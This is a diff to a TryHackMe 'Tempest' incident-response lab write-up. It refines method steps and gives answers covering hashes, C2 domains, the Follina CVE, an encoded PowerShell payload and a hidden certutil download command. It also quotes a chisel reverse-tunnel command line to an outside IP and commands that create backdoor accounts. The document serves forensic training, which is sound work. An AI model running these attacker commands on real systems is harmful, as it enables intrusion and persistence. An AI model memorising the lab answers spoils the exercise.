@@ -20,7 +20,8 @@ Write-up for the TryHackMe **Tempest** room.
 
 **Method**
 
-- Calculate the hash in PowerShell:
+- Open PowerShell in the directory containing `capture.pcapng`.
+- Calculate the SHA256 hash:
 
 ```powershell
 Get-FileHash .\capture.pcapng -Algorithm SHA256
@@ -32,7 +33,8 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 **Method**
 
-- Calculate the hash with `Get-FileHash`.
+- Open PowerShell in the directory containing `sysmon.evtx`.
+- Run `Get-FileHash` with the `SHA256` algorithm.
 
 **Answer:** `665DC3519C2C235188201B5A8594FEA205C3BCBC75193363B87D2837ACA3C91F`
 
@@ -40,7 +42,8 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 **Method**
 
-- Calculate the hash with `Get-FileHash`.
+- Open PowerShell in the directory containing `windows.evtx`.
+- Run `Get-FileHash` with the `SHA256` algorithm.
 
 **Answer:** `D0279D5292BC5B25595115032820C978838678F4333B725998CFE9253E186D60`
 
@@ -52,6 +55,7 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 - Import the Sysmon XML into Sysmon View and look for Chrome downloads of
   `.doc` files.
+- Search the results for a downloaded document named with a `.doc` extension.
 
 **Answer:** `free_magicules.doc`
 
@@ -60,7 +64,8 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 **Method**
 
 - Search Timeline Explorer for `free_magicules.doc`.
-- The events identify `TEMPEST\benimaru`.
+- Review the `User Name` field in the matching events.
+- Record the username and machine in the `username-machine name` format.
 
 **Answer:** `benimaru-TEMPEST`
 
@@ -70,6 +75,7 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 - Search the relevant Sysmon events for the process-creation event associated
   with the document.
+- Locate Microsoft Word in the event details and record its Process ID.
 
 **Answer:** `496`
 
@@ -79,6 +85,7 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 - Correlate the suspicious DNS query with Timeline Explorer events tied to
   the Word process.
+- Identify the resolved IP address in the matching DNS `QueryResult` field.
 
 **Answer:** `167.71.199.191`
 
@@ -88,6 +95,7 @@ Get-FileHash .\capture.pcapng -Algorithm SHA256
 
 - Filter Timeline Explorer for events with the Word process as the parent
   process and inspect the payload field.
+- Inspect the payload field for the Base64-encoded command.
 
 **Answer:**
 
@@ -101,6 +109,7 @@ JGFwcD1bRW52aXJvbm1lbnRdOjpHZXRGb2xkZXJQYXRoKCdBcHBsaWNhdGlvbkRhdGEnKTtjZCAiJGFw
 
 - Research the malicious Word-document payload and the associated document
   exploit.
+- Correlate the payload behavior with the CVE matching remote code execution.
 
 **Answer:** `2022-30190`
 
@@ -111,8 +120,9 @@ JGFwcD1bRW52aXJvbm1lbnRdOjpHZXRGb2xkZXJQYXRoKCdBcHBsaWNhdGlvbkRhdGEnKTtjZCAiJGFw
 **Method**
 
 - Decode the Base64 string to reveal the PowerShell commands.
-- Replace the ApplicationData variable with the compromised user's profile
+- Replace the `$app` ApplicationData value with the compromised user's profile
   path.
+- Follow the `cd` command to the Startup folder to confirm the full target path.
 
 **Answer:** `C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
 
@@ -122,6 +132,7 @@ JGFwcD1bRW52aXJvbm1lbnRdOjpHZXRGb2xkZXJQYXRoKCdBcHBsaWNhdGlvbkRhdGEnKTtjZCAiJGFw
 
 - Filter process-creation events for processes launched by `explorer.exe`,
   particularly startup-folder items.
+- Inspect the PowerShell command line associated with the startup execution.
 
 **Answer:**
 
@@ -135,6 +146,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Search Timeline Explorer for process creation involving `first.exe` and
   inspect the payload hash field.
+- Copy the SHA256 value from the matching file event.
 
 **Answer:** `CE278CA242AA2023A4FE04067B0A32FBD3CA1599746C160949868FFC7FC3D7D8`
 
@@ -143,6 +155,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Filter Sysmon for DNS queries and network connections made by `first.exe`.
+- Identify the destination domain and port in the matching network events.
 
 **Answer:** `resolvecyber.xyz:80`
 
@@ -153,6 +166,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Analyze HTTP traffic associated with `resolvecyber.xyz`.
+- Inspect the request URI and record the full embedded payload URL.
 
 **Answer:** `http://phishteam.xyz/02dcf07/index.html`
 
@@ -161,6 +175,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Decode the URI data found in the C2 HTTP traffic.
+- Determine the encoding method used for the transmitted text.
 
 **Answer:** `Base64`
 
@@ -168,7 +183,8 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 **Method**
 
-- Inspect the C2 URI for the parameter following `?`.
+- Inspect the C2 URI for the parameter that follows `?`.
+- Identify the parameter containing encoded command-result data.
 
 **Answer:** `q`
 
@@ -176,7 +192,8 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 **Method**
 
-- Inspect the C2 requests for the path preceding the command parameter.
+- Inspect the C2 requests for the URI path.
+- Identify the path used immediately before the command parameter.
 
 **Answer:** `/9ab62b5`
 
@@ -185,6 +202,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Review the HTTP request details in Brim or Wireshark.
+- Record the method used by the C2 binary.
 
 **Answer:** `GET`
 
@@ -192,7 +210,8 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 **Method**
 
-- Identify the language from the HTTP user-agent information.
+- Review the C2 HTTP request headers.
+- Identify the programming language indicated by the user agent.
 
 **Answer:** `nim`
 
@@ -203,6 +222,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Filter C2 traffic in Brim and decode the transmitted request data.
+- Search the decoded output for discovered credentials or sensitive data.
 
 **Answer:** `infernotempest`
 
@@ -211,6 +231,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Decode the C2 command output that reported listening ports.
+- Identify the port associated with remote-shell or WinRM functionality.
 
 **Answer:** `5985`
 
@@ -220,6 +241,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Search for the downloaded `ch.exe` binary and review its process command
   line in Timeline Explorer.
+- Record the executable path and connection arguments.
 
 **Answer:** `C:\Users\benimaru\Downloads\ch.exe client 167.71.199.191:8080 R:socks`
 
@@ -228,6 +250,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search Timeline Explorer for `ch.exe` and inspect the payload hash field.
+- Copy the SHA256 value from the matching file event.
 
 **Answer:** `8A99353662CCAE117D2BB22EFD8C43D7169060450BE413AF763E8AD7522D2451`
 
@@ -236,6 +259,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search the hash in an online malware or hash-analysis database.
+- Identify the tool name associated with the matching hash.
 
 **Answer:** `chisel`
 
@@ -245,6 +269,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Correlate the harvested credential use with the service commonly exposed on
   the discovered WinRM port.
+- Confirm the authentication service from the succeeding process activity.
 
 **Answer:** `winrm`
 
@@ -256,6 +281,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Search Timeline Explorer for newly downloaded binaries following privilege
   discovery.
+- Record the binary name and its SHA256 hash.
 
 **Answer:** `spf.exe`, `8524FBC0D73E711E69D60C64F1F1B7BEF35C986705880643DD4D5E17779E586D`
 
@@ -264,6 +290,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search the hash in an online malware or hash-analysis database.
+- Identify the privilege-escalation tool associated with the matching hash.
 
 **Answer:** `printspoofer`
 
@@ -273,6 +300,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Review the capability of PrintSpofer and the privileges assigned to the
   compromised user.
+- Identify the privilege used to impersonate another process.
 
 **Answer:** `SeImpersonatePrivilege`
 
@@ -281,6 +309,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search the Sysmon process-creation events for `spf.exe`.
+- Inspect the command line for the additional binary used to establish C2.
 
 **Answer:** `final.exe`
 
@@ -290,6 +319,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Inspect network traffic associated with `final.exe` and IP address
   `167.71.222.162`.
+- Identify the destination port used by the connection.
 
 **Answer:** `8080`
 
@@ -300,6 +330,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search Sysmon logs for account-management process creation.
+- Identify the usernames from the successful `net user` commands.
 
 **Answer:** `shion`, `shuna`
 
@@ -308,6 +339,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Review the failed `net user` commands in the process-creation logs.
+- Compare the failed commands with the later successful commands.
 
 **Answer:** `/add`
 
@@ -316,6 +348,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search the Windows event log for account creation events.
+- Identify the event ID recorded for successful account creation.
 
 **Answer:** `4720`
 
@@ -324,6 +357,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search Sysmon logs for local-group modification commands.
+- Record the complete `net localgroup` command.
 
 **Answer:** `net localgroup administrators shion /add`
 
@@ -332,6 +366,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 **Method**
 
 - Search Windows event logs for local Administrators group membership changes.
+- Identify the event ID recorded for the successful membership change.
 
 **Answer:** `4732`
 
@@ -341,6 +376,7 @@ C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certut
 
 - Inspect process creation and service-installation events after account
   creation.
+- Record the `sc.exe` command and service configuration used for persistence.
 
 **Answer:**
 
